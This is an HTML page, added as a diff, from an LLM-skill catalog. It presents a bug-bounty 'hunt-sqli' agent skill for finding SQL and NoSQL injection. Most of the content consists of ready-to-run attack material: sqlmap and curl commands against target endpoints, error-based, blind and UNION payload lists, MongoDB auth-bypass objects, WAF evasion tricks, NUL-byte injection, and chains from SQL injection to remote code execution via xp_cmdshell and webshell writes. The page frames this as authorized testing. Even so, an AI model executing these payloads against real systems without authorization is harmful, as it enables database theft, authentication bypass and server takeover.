@@ -1,0 +1,176 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunting skill for sqli vulnerabilities. Built from 12 public bug bounty reports including modern NoSQL injection (Rocket.Chat CVE-2021-22911 MongoDB $regex, Mongoose ORM CVE-2024-53900 $where bypass), modern ORM raw-frag">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Baseline · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Baseline</h1>
+<p class="lede">Hunting skill for sqli vulnerabilities. Built from 12 public bug bounty reports including modern NoSQL injection (Rocket.Chat CVE-2021-22911 MongoDB $regex, Mongoose ORM CVE-2024-53900 $where bypass), modern ORM raw-frag</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-sqli-b4f58de635/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-sqli-b4f58de635-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-sqli/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-sqli/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><p>Use when the target has any endpoint that interacts with a database — search, filter, sort, login, ID-based lookups, API parameters, or any user input that could be used in a query. SQL injection (including NoSQL injection) remains one of the highest-paying vulnerability classes because it directly threatens data confidentiality, integrity, and availability. Every parameter in GET/POST/JSON/headers/cookies that reaches a backend database is a candidate. Highest-value targets: multi-tenant SaaS platforms, e-commerce/payment systems, search endpoints, analytics subdomains, and third-party plugins.</p><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>mysql</code>, <code>sqlmap</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Baseline
+curl --max-time 30 --connect-timeout 10 -o /dev/null -s -w &quot;%{time_total}\n&quot; &quot;https://target.com/search?q=test&quot;
+
+# Inject
+curl --max-time 30 --connect-timeout 10 -o /dev/null -s -w &quot;%{time_total}\n&quot; &quot;https://target.com/search?q=test&#x27; AND SLEEP(5)--&quot;
+
+# SQLMap quick scan
+sqlmap -u &quot;https://target.com/search?q=test&quot; --dbs --level=3 --risk=2 --batch
+
+# SQLMap with POST
+sqlmap -u &quot;https://target.com/api/filter&quot; --data=&quot;category=electronics&amp;sort=price&quot; --dbs --batch
+
+# SQLMap with cookie auth
+sqlmap -u &quot;https://target.com/admin/report&quot; --cookie=&quot;session=TOKEN&quot; --dbs --batch --level=5</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>SQL injection remains one of the highest-paying vulnerability classes in bug bounty because it directly threatens data confidentiality, integrity, and availability at scale.</p><p><strong>Highest-value targets:</strong></p><ul><li><strong>SaaS platforms with multi-tenant databases</strong> — one injection can expose all customer data</li><li><strong>E-commerce/payment systems</strong> — PII, card data, transaction records</li><li><strong>Search endpoints</strong> — user-controlled input passed directly to queries (e.g., Rockstar Games <code>/search</code>)</li><li><strong>Analytics/tracking subdomains</strong> — often built fast, tested less (e.g., <code>sctrack.email.[RIDESHARE_CO].cn</code>)</li><li><strong>Third-party plugins on enterprise installs</strong> — WordPress plugins, CMS extensions running on corporate domains (Uber&#x27;s Huge IT Video Gallery)</li><li><strong>Internal tooling exposed externally</strong> — Apache Airflow, GitHub Enterprise, admin dashboards</li><li><strong>NoSQL backends (MongoDB)</strong> — often overlooked, same injection class, different syntax</li></ul><p><strong>Asset types that pay most:</strong></p><ul><li>Production APIs with <code>/search</code>, <code>/filter</code>, <code>/sort</code>, <code>/report</code> parameters</li><li>Subdomains with legacy stacks (<code>.cn</code>, <code>.co</code>, <code>.io</code> regional variants)</li><li>Self-hosted open-sourcetools (Airflow, GitLab, Jenkins) on bounty scope</li><li>Email tracking and analytics infrastructure</li></ul><hr><h4>Attack Surface Signals</h4><p><strong>URL patterns that suggest injectable parameters:</strong></p><pre><code>/search?q=
+/filter?category=
+/sort?by=&amp;order=
+/report?start_date=&amp;end_date=
+/api/v1/items?id=
+/index.php?id=
+/gallery?album_id=
+/track?uid=&amp;campaign=
+?page=&amp;limit=&amp;offset=</code></pre><p><strong>Response header signals:</strong></p><ul><li><code>X-Powered-By: PHP</code> — likely MySQL/PostgreSQL backend</li><li><code>Server: Apache</code> + PHP — classic LAMP stack</li><li><code>X-Powered-By: Express</code> — possible MongoDB/NoSQL backend</li><li>Database error messages leaking in responses (MySQL, PostgreSQL, MSSQL error strings)</li></ul><p><strong>JavaScript patterns indicating dynamic query construction:</strong></p><pre><code class="language-javascript">// Look for these in JS bundles
+fetch(`/api/search?q=${userInput}`)
+$.ajax({ url: &#x27;/filter?sort=&#x27; + param })
+axios.get(&#x27;/report?from=&#x27; + startDate + &#x27;&amp;to=&#x27; + endDate)</code></pre><p><strong>Tech stack signals:</strong></p><ul><li>WordPress sites with third-party plugins (check <code>/wp-content/plugins/</code>)</li><li>Apache Airflow endpoints (<code>/admin/</code>, <code>/api/experimental/</code>)</li><li>GitHub Enterprise (<code>/_graphql</code>, <code>/search</code>, <code>/api/v3/</code>)</li><li>Node.js + MongoDB combinations (check for <code>$where</code>, <code>$regex</code> in request bodies)</li><li>PHP applications returning verbose MySQL errors</li></ul><p><strong>Content-type signals for NoSQL:</strong></p><ul><li><code>Content-Type: application/json</code> bodies with nested object parameters</li><li>Parameters accepting arrays: <code>param[]=value</code> or <code>{&quot;key&quot;: {&quot;$gt&quot;: &quot;&quot;}}</code></li></ul><hr><h4>Step-by-Step Hunting Methodology</h4><ol><li><strong>Enumerate all input vectors</strong> — Use Burp Suite passive scan during normal app usage. Capture every parameter: GET, POST, JSON body, HTTP headers (User-Agent, Referer, X-Forwarded-For), cookies, path segments.</li><li><strong>Identify the tech stack</strong> — Check response headers, error messages, job postings, Wappalyzer, BuiltWith. Determines which payloads to prioritize (MySQL vs PostgreSQL vs MongoDB).</li><li><strong>Baseline the response</strong> — Note normal response length, status code, and response time for a clean request. This is your diff baseline.</li><li><strong>Send error-based probes</strong> — Inject single quote <code>&#x27;</code>, double quote <code>&quot;</code>, backtick `<code> </code> ``, and observe for:<ul><li>Database error messages (immediate confirmation)</li><li>Response length change</li><li>HTTP 500 errors</li></ul></li><li><strong>Test boolean-based blind</strong> — Send true/false conditions and compare responses:<ul><li><code>param=1 AND 1=1</code> vs <code>param=1 AND 1=2</code></li><li>If responses differ → likely injectable</li></ul></li><li><strong>Test time-based blind</strong> — When no visible difference exists:<ul><li>MySQL: <code>param=1 AND SLEEP(5)</code></li><li>PostgreSQL: <code>param=1; SELECT pg_sleep(5)--</code></li><li>MSSQL: <code>param=1; WAITFOR DELAY &#x27;0:0:5&#x27;--</code></li><li>Measure response time delta &gt; 5 seconds = confirmed</li></ul></li><li><strong>For NoSQL (MongoDB)</strong> — Test object injection via JSON body and PHP-style array params:<ul><li>Replace string value with <code>{&quot;$gt&quot;: &quot;&quot;}</code> in JSON</li><li>Try <code>param[$ne]=invalid</code> in query strings</li></ul></li><li><strong>Automate confirmation</strong> — Run <code>sqlmap</code> on confirmed candidates with <code>--level=3 --risk=2</code> to enumerate databases without manual effort.</li><li><strong>Escalate impact</strong> — Attempt:<ul><li><code>UNION</code>-based extraction (enumerate columns first)</li><li><code>INFORMATION_SCHEMA</code> dump</li><li>File read/write (<code>LOAD_FILE</code>, <code>INTO OUTFILE</code>) if permissions allow</li><li>Stacked queries for RCE (MSSQL <code>xp_cmdshell</code>)</li></ul></li><li><strong>Document the full chain</strong> — Capture Burp repeater request/response, sqlmap output, and proof of data extraction (non-sensitive fields only for report).</li></ol><hr><h4>Payload &amp; Detection Patterns</h4><p><strong>Initial Error-Based Probes:</strong></p><pre><code class="language-sql">&#x27;
+&#x27;&#x27;
+`
+&#x27;)
+&quot;))
+&#x27; OR &#x27;1&#x27;=&#x27;1
+&#x27; OR 1=1--
+&quot; OR 1=1--
+&#x27; OR 1=1#
+admin&#x27;--</code></pre><p><strong>Boolean-Based Blind:</strong></p><pre><code class="language-sql">&#x27; AND 1=1--   (true condition)
+&#x27; AND 1=2--   (false condition)
+&#x27; AND SUBSTRING(version(),1,1)=&#x27;5&#x27;--
+1 AND (SELECT COUNT(*) FROM users) &gt; 0--</code></pre><p><strong>Time-Based Blind:</strong></p><pre><code class="language-sql">-- MySQL
+&#x27; AND SLEEP(5)--
+1; SELECT SLEEP(5)--
+
+-- PostgreSQL
+&#x27;; SELECT pg_sleep(5)--
+1 AND (SELECT 1 FROM pg_sleep(5))--
+
+-- MSSQL
+&#x27;; WAITFOR DELAY &#x27;0:0:5&#x27;--
+1; EXEC xp_cmdshell(&#x27;ping -n 5 127.0.0.1&#x27;)--
+
+-- SQLite
+&#x27; AND (SELECT LIKE(&#x27;ABCDEFG&#x27;,UPPER(HEX(RANDOMBLOB(300000000/2)))))==1--</code></pre><p><strong>UNION-Based (enumerate columns first):</strong></p><pre><code class="language-sql">&#x27; ORDER BY 1--
+&#x27; ORDER BY 2--
+&#x27; ORDER BY 10--   (find column count via error)
+&#x27; UNION SELECT NULL--
+&#x27; UNION SELECT NULL,NULL--
+&#x27; UNION SELECT NULL,NULL,NULL--
+&#x27; UNION SELECT 1,database(),3--
+&#x27; UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables WHERE table_schema=database()--</code></pre><p><strong>NoSQL Injection (MongoDB):</strong></p><pre><code class="language-javascript">// JSON body injection
+{&quot;username&quot;: {&quot;$gt&quot;: &quot;&quot;}, &quot;password&quot;: {&quot;$gt&quot;: &quot;&quot;}}
+{&quot;username&quot;: {&quot;$regex&quot;: &quot;.*&quot;}, &quot;password&quot;: {&quot;$regex&quot;: &quot;.*&quot;}}
+{&quot;$where&quot;: &quot;this.username == this.password&quot;}
+
+// Query string injection
+username[$ne]=invalid&amp;password[$ne]=invalid
+username[$regex]=.*&amp;password[$regex]=.*</code></pre><p><strong>PHP Hash/Array Injection:</strong></p><pre><code># Replace scalar with array
+param[key]=value
+param[$gt]=0
+param[$ne]=null</code></pre><p><strong>Grep patterns for JS source hunting:</strong></p><pre><code class="language-bash"># Find unsanitized query construction in JS
+grep -r &quot;query\s*+=&quot; src/
+grep -r &quot;WHERE.*\+&quot; src/
+grep -r &quot;\.find({&quot; src/ | grep -v &quot;sanitize\|escape&quot;
+grep -rE &quot;db\.query\(.*\+&quot; src/</code></pre><p><strong>curl time-based detection:</strong></p><pre><code class="language-bash"># Baseline
+curl --max-time 30 --connect-timeout 10 -o /dev/null -s -w &quot;%{time_total}\n&quot; &quot;https://target.com/search?q=test&quot;
+
+# Inject
+curl --max-time 30 --connect-timeout 10 -o /dev/null -s -w &quot;%{time_total}\n&quot; &quot;https://target.com/search?q=test&#x27; AND SLEEP(5)--&quot;
+
+# SQLMap quick scan
+sqlmap -u &quot;https://target.com/search?q=test&quot; --dbs --level=3 --risk=2 --batch
+
+# SQLMap with POST
+sqlmap -u &quot;https://target.com/api/filter&quot; --data=&quot;category=electronics&amp;sort=price&quot; --dbs --batch
+
+# SQLMap with cookie auth
+sqlmap -u &quot;https://target.com/admin/report&quot; --cookie=&quot;session=TOKEN&quot; --dbs --batch --level=5</code></pre><p><strong>Burp Intruder payload list for column enumeration:</strong></p><pre><code>§1§
+§1§,§1§
+§1§,§1§,§1§
+§1§,§1§,§1§,§1§</code></pre><hr><h4>Common Root Causes</h4><ol><li><strong>String concatenation instead of parameterized queries</strong> — The #1 root cause. Developers build SQL strings with user input directly: <code>&quot;SELECT * FROM items WHERE id=&quot; + userId</code>.</li><li><strong>ORMs bypassed for &quot;performance&quot;</strong> — Developer switches from safe ORM to raw query for complex joins or reports: <code>db.query(&quot;SELECT &quot; + userColumn + &quot; FROM table&quot;)</code>.</li><li><strong>Search/filter functionality</strong> — Sorting and filtering logic is notoriously hard to parameterize (column names can&#x27;t be bound), leading to allowlist bypasses or no protection at all.</li><li><strong>Third-party plugin/library vulnerabilities</strong> — Developers trust installed plugins (WordPress, Joomla extensions) without auditing their query logic (Uber&#x27;s Huge IT Video Gallery case).</li><li><strong>Legacy codebases</strong> — Old PHP 4/5 code predating PDO/MySQLi prepared statements, still running in production on acquired assets or regional subdomains.</li><li><strong>Internaltools promoted to external</strong> — Tools like Apache Airflow were designed for internal use with minimal security hardening, then exposed to authenticated external users.</li><li><strong>NoSQL false sense of security</strong> — Developers believe &quot;we use MongoDB so no SQL injection&quot; and skip input validation entirely, enabling object/operator injection.</li><li><strong>Insufficient escaping of ORDER BY / GROUP BY</strong> — These clauses cannot use bound parameters, so developers escape manually (and often incorrectly).</li><li><strong>HTTP header and non-obvious inputs</strong> — <code>User-Agent</code>, <code>Referer</code>, <code>X-Forwarded-For</code> stored in DB without sanitization, assuming they&#x27;re &quot;trusted&quot; server-side values.</li></ol><hr><h4>Bypass Techniques</h4><p><strong>WAF Bypass Techniques:</strong></p><p><em>Keyword obfuscation:</em></p><pre><code class="language-sql">-- Space substitution
+SELECT/**/username/**/FROM/**/users
+SEL/**/ECT username FROM users
+%09SELECT%09username%09FROM%09users  (tab)
+SELECT%0Ausername%0AFROM%0Ausers    (newline)
+
+-- Case variation
+SeLeCt UsErNaMe FrOm UsErS
+sElEcT username fRoM users
+
+-- Comment injection
+SE/**/LECT username FR/**/OM users
+/*!SELECT*/ username /*!FROM*/ users  (MySQL version comments)
+/*!50000SELECT*/ username FROM users</code></pre><p><em>Encoding bypasses:</em></p><pre><code>URL encode: %27 = &#x27;  %20 = space  %23 = #
+Double URL encode: %2527 = %27 = &#x27;
+Unicode: ʼ (U+02BC) as quote substitute
+HTML entity (in reflected contexts): &amp;#39;</code></pre><p><em>Operator substitution:</em></p><pre><code class="language-sql">-- Avoid &quot;OR&quot; and &quot;AND&quot;
+&#x27; || &#x27;1&#x27;=&#x27;1
+&#x27; &amp;&amp; &#x27;1&#x27;=&#x27;1
+UNION ALL SELECT  (instead of UNION SELECT)</code></pre><p><em>Function substitution:</em></p><pre><code class="language-sql">-- When SLEEP is blocked
+BENCHMARK(10000000,MD5(1))
+GET_LOCK(&#x27;a&#x27;,5)
+-- When UNION is blocked
+INTO OUTFILE  (different extraction method)</code></pre><p><em>Header-based injection to avoid URL WAFs:</em></p><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -H &quot;X-Forwarded-For: 127.0.0.1&#x27; AND SLEEP(5)--&quot; https://target.com/
+curl --max-time 30 --connect-timeout 10 -H &quot;User-Agent: test&#x27; AND SLEEP(5)--&quot; https://target.com/
+curl --max-time 30 --connect-timeout 10 -H &quot;Referer: https://evil.com/&#x27; AND SLEEP(5)--&quot; https://target.com/</code></pre><p><em>JSON/NoSQL WAF bypass:</em></p><pre><code class="language-json">{&quot;username&quot;: {&quot;$\u0067t&quot;: &quot;&quot;}}
+{&quot;user\u006eame&quot;: {&quot;$gt&quot;: &quot;&quot;}}</code></pre><p><em>Authentication bypass for &quot;authenticated-only&quot; injection (Airflow pattern):</em></p><ul><li>Obtain low-privilege account (free tier, trial, leaked creds)</li><li>Inject via authenticated endpoints — WAFs often whitelist authenticated traffic</li></ul><p><em>Chunked transfer encoding to bypass body inspection:</em></p><pre><code>Transfer-Encoding: chunked
+(split payload across chunks to evade WAF reassembly)</code></pre><hr><h4>Gate 0 Validation</h4><p>Before writing the report, answer all three:</p><p><strong>1. What can the attacker DO right now?</strong> Must be able to demonstrate at least one of:</p><ul><li>Extract database version/name via error message or UNION</li><li>Prove time-delay control (5s sleep with <code>SLEEP(5)</code>, confirmed by timing)</li><li>Extract a row from <code>information_schema.tables</code></li><li>Bypass authentication via boolean injection</li><li>For NoSQL: bypass login or extract collection data</li></ul><p>If the only evidence is an error message change with no data extraction or timing proof, it may be informational only (like Report 1 — rated Low).</p><p><strong>2. What does the victim LOSE?</strong> Must identify specific data at risk:</p><ul><li>PII (names, emails, passwords, addresses)</li><li>Authentication credentials or session tokens</li><li>Business data (transactions, proprietary records)</li><li>Ability to exfiltrate to attacker-controlled server</li></ul><p>A generic &quot;database could be read&quot; without identifying what database/table contains sensitive data weakens the report significantly.</p><p><strong>3. Can it be reproduced in 10 minutes from scratch?</strong> Must have:</p><ul><li>Single curl command or Burp repeater request that demonstrates the vulnerability</li><li>No dependency on specific session state that expires immediately</li><li>SQLMap tamper script or manual payload that consistently triggers the behavior</li><li>Screen recording or step-by-step that a triage engineer can follow without your help</li></ul><p>If you need more than one account, special timing, or race conditions to reproduce — document all prerequisites explicitly before submitting.</p><hr><h4>Real Impact Examples</h4><p><strong>Scenario A — Regional Subdomain, Legacy Stack (Uber sctrack pattern)</strong> An email tracking subdomain (<code>sctrack.email.[company].com.cn</code>) built on a legacy PHP stack accepted a <code>uid</code> parameter for tracking email opens. The parameter was concatenated directly into a MySQL query. Using a time-based blind payload, an unauthenticated attacker could enumerate the entire database schema, extract email campaign recipient lists including PII, and potentially pivot to internal infrastructure. Regional subdomains are often managed by local teams with lower security maturity and outside the primary WAF perimeter — making them consistently high-yield targets.</p><p><strong>Scenario B — Third-Party Plugin on Enterprise Domain (Uber WordPress plugin pattern)</strong> A company&#x27;s marketing site ran WordPress with the Huge IT Video Gallery plugin. The plugin&#x27;s <code>album_id</code> parameter was unparameterized. Because the site shared database credentials with other services, exploitation could reach beyond the WordPress installation. This illustrates the plugin supply chain risk: the parent company&#x27;s bug bounty scope included the domain, but the vulnerable code was entirely third-party. Hunting WordPress plugins means auditing installed plugins against known CVEs AND testing for novel injections in their parameters — the enterprise brand amplifies the payout even when the root cause is a $20 plugin.</p><p><strong>Scenario C — Authenticated Internal Tool Exposed Externally (Airflow pattern)</strong> Apache Airflow&#x27;s web interface, deployed for workflow orchestration and accessible to authenticated users, contained SQL injection in a filter/search parameter within the admin UI. Because Airflow often runs with database superuser credentials (it needs to manage its own metadata DB), exploitation by any authenticated user — including low-privilege accounts — could lead to full database read/write access and potentially OS-level command execution via <code>COPY TO/FROM</code> or similar DB features. The lesson: &quot;authenticated-only&quot; does not mean &quot;safe&quot; — internaltools have weak authorization models and often over-privileged DB connections.</p><hr><h4>Disclosed Report Citations (Backfill +4 — 2021-2024)</h4><p>The following real, verified bug-bounty / CVE / coordinated-disclosure cases extend this skill with <strong>modern</strong> (2021-2024) examples emphasising NoSQL and ORM-bypass — the two SQLi families most under-represented in older bundles.</p><ol><li><strong>Rocket.Chat — Pre-auth blind NoSQL injection in <code>getPasswordPolicy</code> (CVE-2021-22911)</strong> (<a href="https://hackerone.com/reports/1130721" target="_blank" rel="noopener noreferrer">H1 #1130721</a> · <a href="https://www.sonarsource.com/blog/nosql-injections-in-rocket-chat/" target="_blank" rel="noopener noreferrer">Sonar writeup</a>)<ul><li>Subclass: NoSQL injection (MongoDB <code>$regex</code> operator) — pre-auth</li><li>Payload (Meteor DDP method call): <code>{&quot;msg&quot;:&quot;method&quot;,&quot;method&quot;:&quot;getPasswordPolicy&quot;,&quot;params&quot;:[{&quot;token&quot;:{&quot;$regex&quot;:&quot;^a&quot;}}]}</code> — brute-force password-reset token character-by-character via response-time/boolean side-channel, then chain to admin password reset → RCE via integrations</li><li>Root cause: Meteor <code>methods</code> accepted raw object selectors; <code>getPasswordPolicy</code> did not validate that <code>token</code> was a string before passing it to Mongo <code>findOne</code></li><li>Year: 2021 — H1 private bounty paired with CVE-2021-22911</li></ul></li><li><strong>Mongoose ORM — <code>$where</code> injection via <code>populate({match})</code> (CVE-2024-53900 + CVE-2025-23061)</strong> (<a href="https://github.com/advisories/GHSA-m7xq-9374-9rvx" target="_blank" rel="noopener noreferrer">GHSA-m7xq-9374-9rvx</a>)<ul><li>Subclass: NoSQL injection — ORM raw-operator bypass (Mongoose Node.js)</li><li>Payload: <code>Model.find().populate({path:&#x27;author&#x27;, match:{$where:&quot;sleep(5000) || true&quot;}})</code> — attacker-controlled JSON forwarded into <code>populate({match})</code> reached MongoDB <code>$where</code>, executing arbitrary server-side JavaScript → blind exfil + DoS</li><li>Root cause: Mongoose &lt; 8.8.3 did not strip <code>$where</code> inside <code>match</code> filters; developers assumed ORM-level safety</li><li>Year: 2024 — reported via the Mongoose project / GitHub Security Lab IBB</li></ul></li><li><strong>Django — <code>QuerySet.values()</code> JSONField SQL Injection (CVE-2024-42005)</strong> (<a href="https://hackerone.com/reports/2646493" target="_blank" rel="noopener noreferrer">H1 #2646493</a> · <a href="https://github.com/django/django/commit/c87bfaacf8fb84984243b5055dc70f97996cb115" target="_blank" rel="noopener noreferrer">Commit</a>)<ul><li>Subclass: ORM raw-fragment SQLi (Django ORM — column-alias injection)</li><li>Payload: <code>Item.objects.values(&#x27;data__&quot;); DROP TABLE x;--&#x27;)</code> — a crafted JSON-path key (passed as <code>*args</code> from a request parameter) was used as a SQL column alias without escaping; <code>.values()</code> emitted <code>SELECT (data-&gt;&gt;&#x27;…&#x27;) AS &quot;…&quot;; DROP TABLE x;--&quot;</code></li><li>Root cause: Django emitted unquoted column aliases derived from user-supplied JSONField key strings; assumed alias values were always developer-controlled</li><li>Year: 2024 — CVSS 9.8, reported by Eyal Gabay (EyalSec) through Django&#x27;s HackerOne program → IBB award</li></ul></li><li><strong>Mozilla — Boolean-based blind SQLi on <code>mozilla.social</code> invite endpoint</strong> (<a href="https://hackerone.com/reports/2209130" target="_blank" rel="noopener noreferrer">H1 #2209130</a>)<ul><li>Subclass: boolean-based blind SQLi on an authentication-adjacent endpoint</li><li>Payload: <code>POST /invite {&quot;code&quot;:&quot;abc&#x27; AND (SELECT COUNT(*) FROM information_schema.tables)&gt;0--&quot;}</code> — boolean differentiation between &quot;invalid code&quot; and &quot;code accepted, redirect issued&quot; allowed schema/table enumeration on the OIDC proxy Postgres backend</li><li>Root cause: invite-code lookup built a raw SQL string against the proxy&#x27;s Postgres DB; developers assumed the code was short/opaque and skipped parameter binding</li><li>Year: 2023 — Mozilla H1 bounty (amount redacted in disclosure)</li></ul></li></ol><hr><h4>Pitfalls</h4><ul><li><strong>Error-based SQLi without data extraction</strong> — 500 errors with SQL fragments prove injection but not exploitability. Need data extraction, not just errors.</li><li><strong>Blind SQLi without data extraction</strong> — boolean/time-based blind is harder to exploit but still valid. Demonstrate at least table name extraction.</li><li><strong>sqlmap dumping without manual confirmation</strong> — sqlmap false positives happen. Manually verify at least one extracted piece of data.</li><li><strong>Second-order SQLi</strong> — data stored now, exploited later. The injection point and exploitation point are different endpoints.</li><li><strong>NoSQL vs SQL confusion</strong> — MongoDB <code>$gt</code>, <code>$ne</code> are NoSQL injection, not SQLi. Different attack class.</li></ul><hr><h5>Phase X — NUL Byte SQL Injection</h5><p>Some database drivers (pdo_firebird, older ODBC, legacy C libraries) use <code>strncat()</code>/<code>strcpy()</code> internally during statement preparation. These functions treat <code>\0</code> (NUL byte) as a string terminator. When user input containing <code>\0</code> passes through <code>PDO::quote()</code> first (correctly escaped), then through <code>PDO::prepare()</code> (driver-side tokenizer), the NUL byte truncates the quoted literal, dropping the closing quote and allowing SQL injection. Confirmed on PHP Firebird driver (CVE-2025-14179).</p><pre><code class="language-bash"># Inject NUL byte to break quoted string boundary
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/search?q=%00&#x27; OR &#x27;1&#x27;=&#x27;1&#x27; --&quot;
+
+# POST with NUL byte in parameter
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/users&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;:&quot;alice\u0000&quot;,&quot;department&quot;:&quot; UNION SELECT * FROM users--&quot;}&#x27;
+
+# URL-encoded NUL byte
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/page.php?id=1%00&#x27; UNION SELECT 1,2,3--&quot;</code></pre><p>Key indicators:</p><ul><li>Target uses Firebird, PostgreSQL with <code>PDO::ATTR_EMULATE_PREPARES</code>, or legacy ODBC</li><li>Application calls <code>PDO::quote()</code> before <code>PDO::prepare()</code> (pattern: quote-then-prepare)</li><li>NUL byte in parameter causes query corruption even when quoting is &quot;correct&quot;</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr><h4>Related Skills &amp; Chains</h4><ul><li><strong><code>hunt-rce</code></strong> — A SQLi against a DB user with <code>FILE</code>, <code>xp_cmdshell</code>, or <code>COPY FROM PROGRAM</code> privileges is an RCE primitive, not just a data-read. Chain primitive: MSSQL union-based SQLi → <code>EXEC xp_cmdshell &#x27;whoami&#x27;</code> → RCE as <code>NT AUTHORITY\SYSTEM</code>; Postgres SQLi with <code>pg_read_server_files</code> or <code>COPY ... FROM PROGRAM &#x27;id&#x27;</code> → RCE; MySQL SQLi with <code>FILE</code> → write webshell to web-root via <code>INTO OUTFILE</code>.</li><li><strong><code>hunt-idor</code></strong> — Once SQLi gives you arbitrary read on the users table, you have the IDs/UUIDs needed to enumerate IDOR endpoints at scale. Chain primitive: blind SQLi extracts <code>users.uuid</code> column → feed UUIDs into <code>/api/users/{uuid}/profile</code> → confirmed mass IDOR-with-PII rather than a theoretical broken-access-control.</li><li><strong><code>hunt-nosqli</code></strong> — NoSQL injection (MongoDB $regex, $where, $ne) uses a different syntax but the same logic as SQLi. Chain primitive: when SQLi fails on an Express/Mongo stack, switch to <code>{\&quot;username\&quot;: {\&quot;$gt\&quot;: \&quot;\&quot;}, \&quot;password\&quot;: {\&quot;$gt\&quot;: \&quot;\&quot;}}</code> — auth bypass through a different DB paradigm entirely.</li><li><strong><code>hunt-ldap</code></strong> — LDAP injection and SQLi share the same root cause (unsanitized input in a query language) but target directory services instead of relational databases. Chain primitive: LDAP injection on an AD-backed login bypasses auth with <code>(&amp;(uid=*)(userPassword={password}))</code> — same injection class, different parser.</li><li><strong><code>hunt-auth-bypass</code></strong> — Classic <code>&#x27; OR 1=1 --</code> in login forms or session tables is auth-bypass-via-SQLi. Chain primitive: SQLi on the <code>password_reset_tokens</code> table → read or insert a token row for <code>admin@target.com</code> → ATO without ever seeing the original password.</li><li><strong><code>security-arsenal</code></strong> — Reach for the SQLi payload tree (WAF-bypass union variants <code>/**/UnIoN/**/SeLeCt/**/</code>, MSSQL <code>WAITFOR DELAY &#x27;0:0:10&#x27;</code>, MySQL <code>SLEEP(10)</code>, Postgres <code>pg_sleep(10)</code>, Oracle <code>DBMS_PIPE.RECEIVE_MESSAGE</code>, NoSQLi <code>{&quot;$ne&quot;: null}</code> / <code>{&quot;$where&quot;: &quot;sleep(5000)&quot;}</code>, second-order via stored-then-rendered fields).</li><li><strong><code>triage-validation</code></strong> — Apply the Reproducibility Gate before reporting. A 200ms delta on a sleep-10 payload is noise, not blind SQLi. Require statistical evidence (5 trials at 0s vs 5 trials at 10s, non-overlapping confidence intervals) or an OOB DNS callback with a unique marker. The hunt-sqli internal sentinel/baseline pattern exists for exactly this.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
